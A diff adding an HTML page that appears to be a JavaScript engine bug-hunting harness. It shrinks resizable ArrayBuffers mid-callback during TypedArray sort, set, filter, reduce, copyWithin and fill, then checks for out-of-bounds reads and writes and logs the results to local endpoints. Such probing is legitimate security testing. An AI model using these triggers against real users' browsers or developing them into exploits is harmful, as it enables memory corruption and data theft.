@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S13CB</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function f2hex(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S13CB: TypedArray callback TOCTOU ===");
+
+// === CA: TypedArray.sort with comparator that resizes RAB ===
+L("--- CA: sort + RAB resize ---");
+try{
+  var rab = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta = new Int32Array(rab); // 64 elements
+  for(var i=0;i<64;i++) ta[i] = 64-i; // descending
+
+  var resized = false;
+  var callCount = 0;
+  var postResizeAccess = 0;
+
+  var result = ta.sort(function(a,b){
+    callCount++;
+    if(!resized && callCount > 5){
+      resized = true;
+      L("CA: resizing RAB 256->8 at call "+callCount);
+      rab.resize(8);
+      L("CA: RAB resized, ta.length="+ta.length);
+    }
+    if(resized) postResizeAccess++;
+    return a - b;
+  });
+
+  L("CA: sort done, calls="+callCount+" postResize="+postResizeAccess);
+  L("CA: ta.length="+ta.length+" ta.byteLength="+ta.byteLength);
+  L("CA: rab.byteLength="+rab.byteLength);
+  L("CA: result.length="+result.length);
+
+  // Read remaining elements
+  for(var i=0;i<Math.min(ta.length,8);i++){
+    L("CA: ta["+i+"]="+ta[i]);
+  }
+
+  // Check if sort returned a view with old length
+  if(result.length > ta.length){
+    L("CA: *** RESULT LENGTH MISMATCH! result="+result.length+" ta="+ta.length+" ***");
+    for(var i=ta.length;i<result.length;i++){
+      L("CA: result["+i+"]="+result[i]+" hex="+f2hex(result[i]));
+    }
+  }
+}catch(e){L("CA: "+e.message);}
+
+// === CB: TypedArray.set with Proxy source + resize ===
+L("--- CB: set + Proxy source + resize ---");
+try{
+  var rab2 = new ArrayBuffer(256, {maxByteLength: 256});
+  var dst = new Uint8Array(rab2);
+  for(var i=0;i<256;i++) dst[i] = 0;
+
+  // Source with Proxy-like behavior via array-like object
+  var setResized = false;
+  var readCount = 0;
+  var source = {length: 256};
+  for(var i=0;i<256;i++){
+    (function(idx){
+      Object.defineProperty(source, String(idx), {
+        enumerable: true,
+        get: function(){
+          readCount++;
+          if(!setResized && idx === 10){
+            setResized = true;
+            L("CB: source[10] getter, shrinking 256->16");
+            rab2.resize(16);
+          }
+          return 0xAA;
+        }
+      });
+    })(i);
+  }
+
+  try{
+    dst.set(source);
+    L("CB: set completed, reads="+readCount);
+  }catch(e2){
+    L("CB: set threw: "+e2.message+" reads="+readCount);
+  }
+
+  L("CB: dst.length="+dst.length+" rab2.byteLength="+rab2.byteLength);
+
+  // Check if bytes beyond 16 were written
+  var u8 = new Uint8Array(rab2);
+  var written=0;
+  for(var i=16;i<rab2.byteLength;i++){
+    if(u8[i]===0xAA) written++;
+  }
+  L("CB: bytes written beyond resize boundary: "+written);
+  if(written>0) L("CB: *** OOB WRITE VIA SET! ***");
+}catch(e){L("CB: "+e.message);}
+
+// === CC: TypedArray.set with TypedArray source backed by another RAB ===
+L("--- CC: set with TA source from RAB ---");
+try{
+  var rabSrc = new ArrayBuffer(256, {maxByteLength: 256});
+  var src = new Uint8Array(rabSrc);
+  for(var i=0;i<256;i++) src[i] = 0xBB;
+
+  var rabDst = new ArrayBuffer(256, {maxByteLength: 256});
+  var dst2 = new Uint8Array(rabDst);
+
+  // set() reads from src — during copy, shrink SRC
+  // This requires a valueOf on the offset parameter
+  var shrinkSrc = {valueOf: function(){
+    L("CC: valueOf, shrinking src RAB 256->8");
+    rabSrc.resize(8);
+    return 0;
+  }};
+
+  try{
+    dst2.set(src, shrinkSrc);
+    L("CC: set completed");
+  }catch(e2){
+    L("CC: set threw: "+e2.message);
+  }
+
+  L("CC: dst2 first 32B:");
+  var hex="";
+  for(var i=0;i<32;i++) hex+=hexbyte(dst2[i]);
+  L("CC: "+hex);
+
+  // Check if we read beyond shrunken src
+  var bbCount=0;
+  for(var i=0;i<dst2.length;i++) if(dst2[i]===0xBB) bbCount++;
+  L("CC: 0xBB bytes in dst="+bbCount+" (src had 256, shrunk to 8)");
+  if(bbCount > 8) L("CC: *** READ BEYOND SHRUNKEN SOURCE ***");
+}catch(e){L("CC: "+e.message);}
+
+// === CD: TypedArray.filter/map with RAB resize ===
+L("--- CD: filter/map + resize ---");
+try{
+  var rab3 = new ArrayBuffer(128, {maxByteLength: 128});
+  var ta3 = new Float64Array(rab3); // 16 elements
+  for(var i=0;i<16;i++) ta3[i] = i * 100.1;
+
+  var filterResized = false;
+  var filterCount = 0;
+  var filterResult = ta3.filter(function(val, idx){
+    filterCount++;
+    if(!filterResized && idx === 2){
+      filterResized = true;
+      L("CD: filter[2], shrinking 128->16");
+      rab3.resize(16); // 2 float64s
+    }
+    return true; // keep all
+  });
+
+  L("CD: filter done, calls="+filterCount+" result.length="+filterResult.length);
+  for(var i=0;i<filterResult.length;i++){
+    L("CD: filtered["+i+"]="+filterResult[i]+" hex="+f2hex(filterResult[i]));
+  }
+  if(filterResult.length > 2){
+    L("CD: *** FILTER RETURNED ELEMENTS BEYOND RESIZE ***");
+    // Check for non-original values (potential heap data)
+    for(var i=2;i<filterResult.length;i++){
+      var expected = i * 100.1;
+      if(filterResult[i] !== expected){
+        L("CD: *** UNEXPECTED VALUE at ["+i+"]: "+f2hex(filterResult[i])+" expected "+f2hex(expected)+" ***");
+      }
+    }
+  }
+}catch(e){L("CD: "+e.message);}
+
+// === CE: Array.from(TypedArray) with RAB resize ===
+L("--- CE: Array.from + resize ---");
+try{
+  var rab4 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta4 = new Float64Array(rab4); // 32 elements
+  for(var i=0;i<32;i++) ta4[i] = i + 0.5;
+
+  var fromResized = false;
+  var arr = Array.from(ta4, function(val, idx){
+    if(!fromResized && idx === 4){
+      fromResized = true;
+      L("CE: Array.from map[4], shrinking 256->16");
+      rab4.resize(16); // 2 float64s
+    }
+    return val;
+  });
+
+  L("CE: Array.from result length="+arr.length);
+  if(arr.length > 4){
+    for(var i=0;i<arr.length;i++){
+      if(arr[i] !== i + 0.5 && arr[i] !== undefined){
+        L("CE: *** arr["+i+"]="+arr[i]+" hex="+f2hex(arr[i])+" (unexpected) ***");
+      }
+    }
+  }
+  // Check for undefined (OOB reads return undefined)
+  var undefCount=0;
+  for(var i=0;i<arr.length;i++) if(arr[i]===undefined) undefCount++;
+  L("CE: undefined count="+undefCount);
+}catch(e){L("CE: "+e.message);}
+
+// === CF: TypedArray.reduce with RAB resize ===
+L("--- CF: reduce + resize ---");
+try{
+  var rab5 = new ArrayBuffer(128, {maxByteLength: 128});
+  var ta5 = new Float64Array(rab5); // 16 elements
+  for(var i=0;i<16;i++) ta5[i] = 1.0;
+
+  var reduceResized = false;
+  var reduceCount = 0;
+  var sum = ta5.reduce(function(acc, val, idx){
+    reduceCount++;
+    if(!reduceResized && idx === 3){
+      reduceResized = true;
+      L("CF: reduce[3], shrinking 128->8");
+      rab5.resize(8); // 1 float64
+    }
+    return acc + val;
+  }, 0);
+
+  L("CF: reduce done, calls="+reduceCount+" sum="+sum);
+  L("CF: sum hex="+f2hex(sum));
+  // Expected sum if stopped at 3: 1+1+1+1 = 4
+  // If continued: 1*16 = 16
+  // If read OOB: unexpected value
+  if(sum !== 4 && sum !== 16){
+    L("CF: *** UNEXPECTED SUM — possible OOB read in reduce ***");
+  }
+}catch(e){L("CF: "+e.message);}
+
+// === CG: TypedArray.copyWithin with valueOf resize ===
+L("--- CG: copyWithin + valueOf resize ---");
+try{
+  var rab6 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta6 = new Uint8Array(rab6);
+  // First half: 0xAA, second half: 0xBB
+  for(var i=0;i<128;i++) ta6[i] = 0xAA;
+  for(var i=128;i<256;i++) ta6[i] = 0xBB;
+
+  var cwTarget = {valueOf: function(){
+    L("CG: target valueOf, shrinking 256->32");
+    rab6.resize(32);
+    return 0;
+  }};
+
+  try{
+    // Copy from offset 128 to offset 0, length implied
+    ta6.copyWithin(cwTarget, 128);
+    L("CG: copyWithin completed");
+  }catch(e2){
+    L("CG: copyWithin threw: "+e2.message);
+  }
+
+  L("CG: rab6.byteLength="+rab6.byteLength+" ta6.length="+ta6.length);
+  var hex="";
+  for(var i=0;i<Math.min(32,ta6.length);i++) hex+=hexbyte(ta6[i]);
+  L("CG: first 32B: "+hex);
+
+  // If 0xBB is in first 32 bytes, copyWithin read from offset 128 (beyond boundary)
+  var bbInFirst = 0;
+  for(var i=0;i<Math.min(32,ta6.length);i++) if(ta6[i]===0xBB) bbInFirst++;
+  L("CG: 0xBB bytes in first 32: "+bbInFirst);
+  if(bbInFirst > 0) L("CG: *** OOB READ IN COPYWITHIN ***");
+}catch(e){L("CG: "+e.message);}
+
+// === CH: TypedArray.fill with valueOf resize ===
+L("--- CH: fill + valueOf resize ---");
+try{
+  var rab7 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta7 = new Uint8Array(rab7);
+  for(var i=0;i<256;i++) ta7[i] = 0;
+
+  var fillVal = {valueOf: function(){
+    L("CH: value valueOf, shrinking 256->8");
+    rab7.resize(8);
+    return 0xFF;
+  }};
+
+  try{
+    ta7.fill(fillVal, 0, 256);
+    L("CH: fill completed");
+  }catch(e2){
+    L("CH: fill threw: "+e2.message);
+  }
+
+  L("CH: rab7.byteLength="+rab7.byteLength);
+  // If fill wrote beyond 8, OOB write
+  // We can't directly check since RAB is 8 bytes now
+  // But we can grow back and check
+  rab7.resize(256);
+  var ta7b = new Uint8Array(rab7);
+  var ffCount = 0;
+  for(var i=8;i<256;i++) if(ta7b[i]===0xFF) ffCount++;
+  L("CH: 0xFF bytes at 8-255 after re-grow: "+ffCount);
+  if(ffCount > 0) L("CH: *** OOB WRITE PERSISTED AFTER GROW ***");
+}catch(e){L("CH: "+e.message);}
+
+S("DONE");
+L("=== S13CB DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s13cb"}');}catch(e){}
+}
+</script>
+</body>
+</html>
